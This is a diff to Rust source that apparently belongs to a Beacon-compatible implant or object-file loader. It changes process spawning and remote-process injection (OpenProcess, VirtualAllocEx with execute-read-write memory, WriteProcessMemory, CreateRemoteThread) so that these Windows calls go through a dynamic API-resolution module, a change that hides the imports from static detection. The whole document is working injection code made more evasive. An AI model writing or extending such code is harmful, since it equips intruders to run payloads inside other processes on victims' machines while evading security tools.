@@ -240,7 +240,7 @@ pub(crate) unsafe extern "C" fn beacon_spawn_temporary_process(
     si: *mut u8,
     pi: *mut u8,
 ) -> i32 {
-    use windows_sys::Win32::System::Threading::{CREATE_NO_WINDOW, CreateProcessW};
+    use windows_sys::Win32::System::Threading::CREATE_NO_WINDOW;
 
     if si.is_null() || pi.is_null() {
         return 0; // FALSE
@@ -269,7 +269,7 @@ pub(crate) unsafe extern "C" fn beacon_spawn_temporary_process(
     // SAFETY: si and pi point to caller-allocated STARTUPINFOW and
     // PROCESS_INFORMATION structs respectively.  CreateProcessW fills pi.
     let result = unsafe {
-        CreateProcessW(
+        crate::dynapi::create_process_w(
             std::ptr::null(),
             cmd_line.as_mut_ptr(),
             std::ptr::null(),
@@ -314,13 +314,8 @@ pub(crate) unsafe extern "C" fn beacon_inject_process(
     a_len: i32,
 ) {
     use windows_sys::Win32::Foundation::CloseHandle;
-    use windows_sys::Win32::System::Diagnostics::Debug::WriteProcessMemory;
-    use windows_sys::Win32::System::Memory::{
-        MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE, VirtualAllocEx,
-    };
-    use windows_sys::Win32::System::Threading::{
-        CreateRemoteThread, OpenProcess, PROCESS_ALL_ACCESS,
-    };
+    use windows_sys::Win32::System::Memory::{MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE};
+    use windows_sys::Win32::System::Threading::PROCESS_ALL_ACCESS;
 
     if payload.is_null() || p_len <= 0 {
         return;
@@ -338,7 +333,7 @@ pub(crate) unsafe extern "C" fn beacon_inject_process(
             return;
         }
         close_on_exit = true;
-        let h = unsafe { OpenProcess(PROCESS_ALL_ACCESS, 0, pid as u32) };
+        let h = unsafe { crate::dynapi::open_process(PROCESS_ALL_ACCESS, 0, pid as u32) };
         if h.is_null() {
             return;
         }
@@ -348,7 +343,7 @@ pub(crate) unsafe extern "C" fn beacon_inject_process(
     // Allocate and write payload.
     let p_size = p_len as usize;
     let p_remote = unsafe {
-        VirtualAllocEx(
+        crate::dynapi::virtual_alloc_ex(
             handle,
             std::ptr::null(),
             p_size,
@@ -364,7 +359,9 @@ pub(crate) unsafe extern "C" fn beacon_inject_process(
     }
 
     let mut written: usize = 0;
-    let ok = unsafe { WriteProcessMemory(handle, p_remote, payload.cast(), p_size, &mut written) };
+    let ok = unsafe {
+        crate::dynapi::write_process_memory(handle, p_remote, payload.cast(), p_size, &mut written)
+    };
     if ok == 0 {
         if close_on_exit {
             unsafe { CloseHandle(handle) };
@@ -377,7 +374,7 @@ pub(crate) unsafe extern "C" fn beacon_inject_process(
     if !arg.is_null() && a_len > 0 {
         let a_size = a_len as usize;
         a_remote = unsafe {
-            VirtualAllocEx(
+            crate::dynapi::virtual_alloc_ex(
                 handle,
                 std::ptr::null(),
                 a_size,
@@ -387,7 +384,13 @@ pub(crate) unsafe extern "C" fn beacon_inject_process(
         };
         if !a_remote.is_null() {
             unsafe {
-                WriteProcessMemory(handle, a_remote, arg.cast(), a_size, &mut written);
+                crate::dynapi::write_process_memory(
+                    handle,
+                    a_remote,
+                    arg.cast(),
+                    a_size,
+                    &mut written,
+                );
             };
         }
     }
@@ -395,7 +398,7 @@ pub(crate) unsafe extern "C" fn beacon_inject_process(
     // Execute payload via CreateRemoteThread.
     let start = unsafe { p_remote.byte_add(p_offset as usize) };
     unsafe {
-        CreateRemoteThread(
+        crate::dynapi::create_remote_thread(
             handle,
             std::ptr::null(),
             0,
